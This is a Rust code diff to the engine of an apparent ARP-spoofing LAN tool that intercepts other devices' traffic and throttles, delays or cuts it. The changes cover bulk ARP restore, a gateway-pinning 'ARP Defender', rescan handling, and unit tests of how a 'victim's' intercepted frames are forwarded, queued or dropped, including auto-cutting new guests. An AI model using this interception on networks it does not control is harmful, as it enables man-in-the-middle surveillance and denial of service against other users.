@@ -1427,20 +1976,25 @@ impl Engine {
             let _ = cap.send(&net::arp_restore(gw_mac, gw_ip, vmac, vip));
             let _ = cap.send(&net::arp_restore(vmac, vip, gw_mac, gw_ip));
         }
+        self.tx.fetch_add(8, Ordering::Relaxed);
     }
 
     pub fn reset_all(&self) {
         let targets: Vec<(String, Target)> = {
             let mut inner = self.inner.lock();
-            let all: Vec<(String, Target)> = inner
-                .targets
-                .drain()
-                .map(|(k, v)| (k, v))
-                .collect();
-            all
+            inner.targets.drain().collect()
         };
-        for (mac, t) in targets {
-            self.restore_one(&mac, &t);
+        let cap = self.active_capture();
+        for (mac, mut t) in targets {
+            let queued = t.shaper.drain_queued_frames();
+            if let Some(ref cap) = cap {
+                for f in queued {
+                    if cap.send(&f).is_ok() {
+                        self.tx.fetch_add(1, Ordering::Relaxed);
+                    }
+                }
+                self.restore_one_with(cap, &mac, &t);
+            }
             store::log_event("restore", &mac, &t.ip, "bulk restore");
         }
     }
@@ -1457,28 +2011,57 @@ impl Engine {
         store::log_event("lock_new", "", "", if on { "enabled" } else { "disabled" });
     }
 
-    pub fn set_defend(&self, on: bool) {
-        let mut inner = self.inner.lock();
-        inner.defend = on;
-        // Re-pin the gateway MAC at the moment protection is engaged.
-        if on {
-            inner.gateway_mac_known = !net::is_zero(&inner.gateway_mac);
-        }
-        let if_index = inner.adapter.as_ref().map(|a| a.if_index).unwrap_or(0);
-        let gw_ip = inner.gateway_ip.to_string();
-        let gw_mac = net::mac_to_string(&inner.gateway_mac);
-        let pinned = inner.gateway_mac_known && !net::is_zero(&inner.gateway_mac);
-        drop(inner);
+    pub fn set_defend(&self, on: bool) -> Result<(), String> {
+        let (attached, if_index, gw_ip, mut gw_mac, mut gw_known) = {
+            let inner = self.inner.lock();
+            (
+                inner.adapter.is_some(),
+                inner.adapter.as_ref().map(|a| a.if_index).unwrap_or(0),
+                inner.gateway_ip,
+                inner.gateway_mac,
+                inner.gateway_mac_known && !net::is_zero(&inner.gateway_mac),
+            )
+        };
 
-        if pinned {
-            if on {
-                // Pin the real gateway mapping so foreign poison is ignored.
-                let _ = adapter::set_static_neighbor(if_index, &gw_ip, &gw_mac);
-            } else {
-                let _ = adapter::clear_static_neighbor(if_index, &gw_ip);
+        if on {
+            if !attached {
+                return Err("Attach an adapter before enabling ARP Defender".into());
             }
+            if gw_ip.is_unspecified() {
+                return Err("No gateway discovered on the active adapter".into());
+            }
+            if !gw_known {
+                if let Some(m) = adapter::gateway_mac(&gw_ip.to_string())
+                    .or_else(|| adapter::resolve_mac_via_ping(&gw_ip.to_string()))
+                {
+                    if !net::is_zero(&m) {
+                        gw_mac = m;
+                        gw_known = true;
+                        let mut inner = self.inner.lock();
+                        inner.gateway_mac = m;
+                        inner.gateway_mac_known = true;
+                    }
+                }
+            }
+            if !gw_known {
+                return Err("Gateway MAC not yet resolved; try again in a moment".into());
+            }
+            let gw_ip_s = gw_ip.to_string();
+            let gw_mac_s = net::mac_to_string(&gw_mac);
+            adapter::set_static_neighbor(if_index, &gw_ip_s, &gw_mac_s)?;
+            self.inner.lock().defend = true;
+            store::log_event("defend", &gw_mac_s, &gw_ip_s, "enabled");
+            Ok(())
+        } else {
+            self.inner.lock().defend = false;
+            let gw_ip_s = gw_ip.to_string();
+            let gw_mac_s = net::mac_to_string(&gw_mac);
+            if gw_known && !gw_ip.is_unspecified() {
+                let _ = adapter::clear_static_neighbor(if_index, &gw_ip_s);
+            }
+            store::log_event("defend", &gw_mac_s, &gw_ip_s, "disabled");
+            Ok(())
         }
-        store::log_event("defend", &gw_mac, &gw_ip, if on { "enabled" } else { "disabled" });
     }
 
     pub fn bridge_alert(&self) -> Result<(), String> {
@@ -1503,9 +2086,27 @@ impl Engine {
     }
 
     pub fn trigger_rescan(self: &Arc<Self>) {
+        if self
+            .rescan_in_flight
+            .compare_exchange(false, true, Ordering::SeqCst, Ordering::Relaxed)
+            .is_err()
+        {
+            return;
+        }
         let engine = Arc::clone(self);
         thread::spawn(move || {
+            struct Guard<'a>(&'a AtomicBool);
+            impl Drop for Guard<'_> {
+                fn drop(&mut self) {
+                    self.0.store(false, Ordering::SeqCst);
+                }
+            }
+            let _guard = Guard(&engine.rescan_in_flight);
+
             engine.refresh_adapters();
+            let Some((cap, cancel)) = engine.active_session_handle() else {
+                return;
+            };
             {
                 let mut inner = engine.inner.lock();
                 inner.scan_cursor = 1;
@@ -1513,10 +2114,13 @@ impl Engine {
             }
             // Burst-sweep the subnet so new/missed devices answer immediately.
             for _ in 0..10 {
-                engine.scan_round();
+                if cancel.load(Ordering::Relaxed) {
+                    return;
+                }
+                engine.scan_round_with(&cap, &cancel);
             }
-            engine.probe_services();
-            engine.resolve_names();
+            engine.probe_services_with(&cap, &cancel);
+            engine.resolve_names_with(&cancel);
         });
     }
 }
@@ -1536,4 +2140,372 @@ fn now_ms() -> u64 {
 
 fn local_hostname() -> String {
     std::env::var("COMPUTERNAME").unwrap_or_else(|_| "This device".into())
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn make_ipv4_frame(
+        dst_mac: Mac,
+        src_mac: Mac,
+        src_ip: Ipv4Addr,
+        dst_ip: Ipv4Addr,
+        payload_len: usize,
+    ) -> Vec<u8> {
+        let total_len = (20 + payload_len) as u16;
+        let mut f = vec![0u8; 14 + total_len as usize];
+        f[0..6].copy_from_slice(&dst_mac);
+        f[6..12].copy_from_slice(&src_mac);
+        f[12..14].copy_from_slice(&net::ETHERTYPE_IPV4.to_be_bytes());
+        f[14] = 0x45; // IPv4, IHL=5
+        f[16..18].copy_from_slice(&total_len.to_be_bytes());
+        f[22] = 64; // TTL
+        f[23] = 6; // TCP
+        f[26..30].copy_from_slice(&src_ip.octets());
+        f[30..34].copy_from_slice(&dst_ip.octets());
+        f
+    }
+
+    fn seed_test_inner() -> Inner {
+        let self_mac = [0x10, 0x11, 0x12, 0x13, 0x14, 0x15];
+        let gw_mac = [0x64, 0x13, 0x6c, 0x01, 0x02, 0x03];
+        let victim_mac = [0xaa, 0xbb, 0xcc, 0xdd, 0xee, 0x07];
+        let peer_mac = [0xaa, 0xbb, 0xcc, 0xdd, 0xee, 0x09];
+
+        let mut inner = Inner::new_empty();
+        inner.adapter = Some(Adapter {
+            description: "Test Wi-Fi".into(),
+            guid: "{TEST}".into(),
+            pcap_name: "\\Device\\NPF_{TEST}".into(),
+            ip: "192.168.1.5".into(),
+            prefix: 24,
+            subnet: "192.168.1.0".into(),
+            gateway: "192.168.1.1".into(),
+            mac: net::mac_to_string(&self_mac),
+            if_index: 7,
+            link_speed_bps: 100_000_000,
+        });
+        inner.self_mac = self_mac;
+        inner.self_ip = Ipv4Addr::new(192, 168, 1, 5);
+        inner.gateway_ip = Ipv4Addr::new(192, 168, 1, 1);
+        inner.gateway_mac = gw_mac;
+        inner.gateway_mac_known = true;
+        inner.link_bps = 100_000_000;
+
+        let add_host = |inner: &mut Inner, ip: &str, mac: Mac, is_gw: bool, is_self: bool| {
+            let mac_s = net::mac_to_string(&mac);
+            inner.hosts.insert(
+                mac_s.clone(),
+                Host {
+                    ip: ip.into(),
+                    mac: mac_s,
+                    hostname: String::new(),
+                    vendor: "Test".into(),
+                    kind: "device".into(),
+                    online: true,
+                    last_seen_ms: now_ms(),
+                    is_gateway: is_gw,
+                    is_self,
+                    rtt_ms: 1,
+                    cut: false,
+                    speed: 100,
+                    lag_in: 0,
+                    lag_out: 0,
+                },
+            );
+        };
+        add_host(&mut inner, "192.168.1.1", gw_mac, true, false);
+        add_host(&mut inner, "192.168.1.5", self_mac, false, true);
+        add_host(&mut inner, "192.168.1.7", victim_mac, false, false);
+        add_host(&mut inner, "192.168.1.9", peer_mac, false, false);
+        inner
+    }
+
+    #[test]
+    fn shaper_admits_initial_burst_and_never_admits_when_speed_is_zero() {
+        let now = Instant::now();
+        let mut s = Shaper::new_with_speed(50, 100_000_000, now);
+        assert!(
+            s.admit(1500, false),
+            "initial burst must admit a full MTU frame immediately"
+        );
+        assert!(s.admit(1500, true));
+
+        let mut cut = Shaper::new_with_speed(0, 100_000_000, now);
+        cut.refill_at(100_000_000, now + Duration::from_secs(10));
+        assert!(!cut.admit(64, false), "speed=0 must never accumulate tokens");
+        assert!(!cut.admit(64, true), "speed=0 must never accumulate tokens");
+    }
+
+    #[test]
+    fn scan_batch_ips_skips_network_broadcast_and_self() {
+        let self_ip = Ipv4Addr::new(192, 168, 1, 5);
+        let mut seen = std::collections::HashSet::new();
+        let mut cursor = 1u32;
+        for _ in 0..10 {
+            let (ips, next) = scan_batch_ips(self_ip, 24, cursor, SCAN_BATCH);
+            for ip in ips {
+                assert_ne!(ip, Ipv4Addr::new(192, 168, 1, 0), "must skip network");
+                assert_ne!(ip, Ipv4Addr::new(192, 168, 1, 255), "must skip broadcast");
+                assert_ne!(ip, self_ip, "must skip self");
+                seen.insert(ip);
+            }
+            cursor = next;
+        }
+        assert_eq!(seen.len(), 253);
+
+        // /30 has only 2 usable hosts (.1 and .2).
+        let (slash30, _) = scan_batch_ips(Ipv4Addr::new(10, 0, 0, 1), 30, 1, 10);
+        assert_eq!(slash30, vec![Ipv4Addr::new(10, 0, 0, 2)]);
+
+        // /31 and /32 must not panic or yield invalid addresses.
+        assert!(scan_batch_ips(Ipv4Addr::new(10, 0, 0, 1), 31, 1, 10).0.is_empty());
+        assert!(scan_batch_ips(Ipv4Addr::new(10, 0, 0, 1), 32, 1, 10).0.is_empty());
+    }
+
+    #[test]
+    fn route_decision_ignores_broadcast_multicast_and_self_traffic() {
+        let mut inner = seed_test_inner();
+        let victim_mac = [0xaa, 0xbb, 0xcc, 0xdd, 0xee, 0x07];
+        let victim_key = net::mac_to_string(&victim_mac);
+        let self_mac = inner.self_mac;
+        let now = Instant::now();
+
+        inner.apply_speed_change(&victim_key, 50, now).unwrap();
+
+        // L2 broadcast must be ignored, not forwarded as unicast to gateway.
+        let bcast = make_ipv4_frame(
+            net::BROADCAST_MAC,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            Ipv4Addr::new(255, 255, 255, 255),
+            64,
+        );
+        let eth = net::parse_eth(&bcast).unwrap();
+        let ip = net::parse_ipv4(&bcast[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&bcast, &eth, &ip, now), RouteAction::Ignore);
+
+        // L2 multicast (mDNS) must be ignored.
+        let mcast = make_ipv4_frame(
+            net::MDNS_MULTICAST_MAC,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            Ipv4Addr::new(224, 0, 0, 251),
+            64,
+        );
+        let eth = net::parse_eth(&mcast).unwrap();
+        let ip = net::parse_ipv4(&mcast[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&mcast, &eth, &ip, now), RouteAction::Ignore);
+
+        // Unicast L2 to self_mac but IP destined to subnet broadcast must be ignored.
+        let sub_bcast = make_ipv4_frame(
+            self_mac,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            Ipv4Addr::new(192, 168, 1, 255),
+            64,
+        );
+        let eth = net::parse_eth(&sub_bcast).unwrap();
+        let ip = net::parse_ipv4(&sub_bcast[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&sub_bcast, &eth, &ip, now), RouteAction::Ignore);
+
+        // Traffic addressed directly to our own PC (self_ip) must NEVER be hijacked to gateway!
+        let to_self = make_ipv4_frame(
+            self_mac,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            inner.self_ip,
+            64,
+        );
+        let eth = net::parse_eth(&to_self).unwrap();
+        let ip = net::parse_ipv4(&to_self[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&to_self, &eth, &ip, now), RouteAction::Ignore);
+
+        // Traffic originating from self_ip must NEVER be forwarded.
+        let from_self = make_ipv4_frame(
+            self_mac,
+            inner.gateway_mac,
+            inner.self_ip,
+            Ipv4Addr::new(192, 168, 1, 7),
+            64,
+        );
+        let eth = net::parse_eth(&from_self).unwrap();
+        let ip = net::parse_ipv4(&from_self[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&from_self, &eth, &ip, now), RouteAction::Ignore);
+    }
+
+    #[test]
+    fn route_decision_forwards_peers_drops_cut_and_tracks_lag_overflow() {
+        let mut inner = seed_test_inner();
+        let victim_mac = [0xaa, 0xbb, 0xcc, 0xdd, 0xee, 0x07];
+        let peer_mac = [0xaa, 0xbb, 0xcc, 0xdd, 0xee, 0x09];
+        let victim_key = net::mac_to_string(&victim_mac);
+        let self_mac = inner.self_mac;
+        let gw_mac = inner.gateway_mac;
+        let now = Instant::now();
+
+        // Speed 50%: outbound internet -> gw_mac; outbound peer -> peer_mac; inbound -> victim_mac.
+        inner.apply_speed_change(&victim_key, 50, now).unwrap();
+
+        let internet = make_ipv4_frame(
+            self_mac,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            Ipv4Addr::new(1, 1, 1, 1),
+            100,
+        );
+        let eth = net::parse_eth(&internet).unwrap();
+        let ip = net::parse_ipv4(&internet[eth.payload_offset..]).unwrap();
+        assert_eq!(
+            inner.decide_route(&internet, &eth, &ip, now),
+            RouteAction::SendNow {
+                dst_mac: gw_mac,
+                src_mac: self_mac,
+            }
+        );
+
+        let to_peer = make_ipv4_frame(
+            self_mac,
+            victim_mac,
+            Ipv4Addr::new(192, 168, 1, 7),
+            Ipv4Addr::new(192, 168, 1, 9),
+            100,
+        );
+        let eth = net::parse_eth(&to_peer).unwrap();
+        let ip = net::parse_ipv4(&to_peer[eth.payload_offset..]).unwrap();
+        assert_eq!(
+            inner.decide_route(&to_peer, &eth, &ip, now),
+            RouteAction::SendNow {
+                dst_mac: peer_mac,
+                src_mac: self_mac,
+            }
+        );
+
+        let inbound = make_ipv4_frame(
+            self_mac,
+            gw_mac,
+            Ipv4Addr::new(1, 1, 1, 1),
+            Ipv4Addr::new(192, 168, 1, 7),
+            100,
+        );
+        let eth = net::parse_eth(&inbound).unwrap();
+        let ip = net::parse_ipv4(&inbound[eth.payload_offset..]).unwrap();
+        assert_eq!(
+            inner.decide_route(&inbound, &eth, &ip, now),
+            RouteAction::SendNow {
+                dst_mac: victim_mac,
+                src_mac: self_mac,
+            }
+        );
+
+        // Speed 0% (Cut) drops outbound and inbound.
+        inner.apply_speed_change(&victim_key, 0, now).unwrap();
+        let eth = net::parse_eth(&internet).unwrap();
+        let ip = net::parse_ipv4(&internet[eth.payload_offset..]).unwrap();
+        assert_eq!(inner.decide_route(&internet, &eth, &ip, now), RouteAction::Drop);
+
+        // Lag 150ms queues and bounds queue to MAX_LAG_QUEUE with overflow drop count.
+        inner.apply_speed_change(&victim_key, 100, now).unwrap();
+        inner
+            .apply_lag_change(&victim_key, Some(150), Some(150), now)
+            .unwrap();
+        let target = inner.targets.get_mut(&victim_key).unwrap();
+        for _ in 0..MAX_LAG_QUEUE {
+            target
+                .shaper
+                .queue_in
+                .push_back((vec![0u8; 64], now + Duration::from_millis(150)));
+        }
+        let eth = net::parse_eth(&inbound).unwrap();
+        let ip = net::parse_ipv4(&inbound[eth.payload_offset..]).unwrap();
+        assert_eq!(
+            inner.decide_route(&inbound, &eth, &ip, now),
+            RouteAction::Queued {
+                overflow_dropped: 1,
+            }
+        );
+        assert_eq!(inner.targets.get(&victim_key).unwrap().shaper.queue_in.len(), MAX_LAG_QUEUE);
+    }
+
+    #[test]
+    fn target_controls_guard_gateway_self_normalize_mac_and_trigger_restore() {
+        let mut inner = seed_test_inner();
+        let gw_key = net::mac_to_string(&inner.gateway_mac);
+        let self_key = net::mac_to_string(&inner.self_mac);
+        let now = Instant::now();
+
+        assert!(inner.apply_speed_change(&gw_key, 50, now).is_err());
+        assert!(inner.apply_speed_change(&self_key, 50, now).is_err());
+        assert!(inner.apply_lag_change(&gw_key, Some(100), None, now).is_err());
+        assert!(inner.apply_lag_change(&self_key, None, Some(100), now).is_err());
+
+        // Lowercase hyphen MAC must normalize cleanly.
+        let outcome = inner
+            .apply_speed_change("aa-bb-cc-dd-ee-07", 50, now)
+            .unwrap();
+        assert!(matches!(outcome.transition, TargetTransition::Activated));
+        assert_eq!(outcome.canonical_mac, "AA:BB:CC:DD:EE:07");
+        assert!(inner.targets.contains_key("AA:BB:CC:DD:EE:07"));
+
+        // Restoring speed to 100% with zero lag MUST remove target and signal Deactivated
+        // so the caller sends ARP restore packets (never blackholing the victim!).
+        let restore = inner
+            .apply_speed_change("aa:bb:cc:dd:ee:07", 100, now)
+            .unwrap();
+        assert!(matches!(restore.transition, TargetTransition::Deactivated { .. }));
+        assert!(!inner.targets.contains_key("AA:BB:CC:DD:EE:07"));
+
+        // Same lifecycle for lag-only targets.
+        let lag_on = inner
+            .apply_lag_change("aa-bb-cc-dd-ee-07", Some(200), Some(0), now)
+            .unwrap();
+        assert!(matches!(lag_on.transition, TargetTransition::Activated));
+        let lag_off = inner
+            .apply_lag_change("aa:bb:cc:dd:ee:07", Some(0), Some(0), now)
+            .unwrap();
+        assert!(matches!(lag_off.transition, TargetTransition::Deactivated { .. }));
+        assert!(!inner.targets.contains_key("AA:BB:CC:DD:EE:07"));
+    }
+
+    #[test]
+    fn lock_new_never_cuts_gateway_or_self_and_dhcp_zero_ip_does_not_clobber() {
+        let engine = Engine::new();
+        {
+            let mut inner = engine.inner.lock();
+            inner.self_mac = [0x10, 0x11, 0x12, 0x13, 0x14, 0x15];
+            inner.self_ip = Ipv4Addr::new(192, 168, 1, 5);
+            inner.gateway_ip = Ipv4Addr::new(192, 168, 1, 1);
+            inner.lock_new = true;
+        }
+
+        // Gateway and self joining after lock_new=true MUST NOT be cut.
+        engine.touch_host("192.168.1.1", "64:13:6C:01:02:03", 1);
+        engine.touch_host("192.168.1.5", "10:11:12:13:14:15", 0);
+        // Guest joining after lock_new=true MUST be cut.
+        engine.touch_host("192.168.1.44", "AA:BB:CC:DD:EE:44", 3);
+
+        {
+            let inner = engine.inner.lock();
+            assert!(!inner.targets.contains_key("64:13:6C:01:02:03"));
+            assert!(!inner.targets.contains_key("10:11:12:13:14:15"));
+            let guest_target = inner.targets.get("AA:BB:CC:DD:EE:44").unwrap();
+            assert!(guest_target.active);
+            assert_eq!(guest_target.shaper.speed, 0);
+        }
+
+        // DHCP request with 0.0.0.0 source IP must NOT overwrite known host IP.
+        engine.set_hostname("0.0.0.0", "AA:BB:CC:DD:EE:44", "guest-phone");
+        let inner = engine.inner.lock();
+        let guest = inner.hosts.get("AA:BB:CC:DD:EE:44").unwrap();
+        assert_eq!(guest.ip, "192.168.1.44");
+        assert_eq!(guest.hostname, "guest-phone");
+    }
+
+    #[test]
+    fn attach_explicit_unknown_adapter_returns_error_instead_of_fallback() {
+        let engine = Engine::new();
+        let err = engine.attach("\\Device\\NPF_{DEFINITELY-DOES-NOT-EXIST}");
+        assert!(err.is_err());
+    }
 }
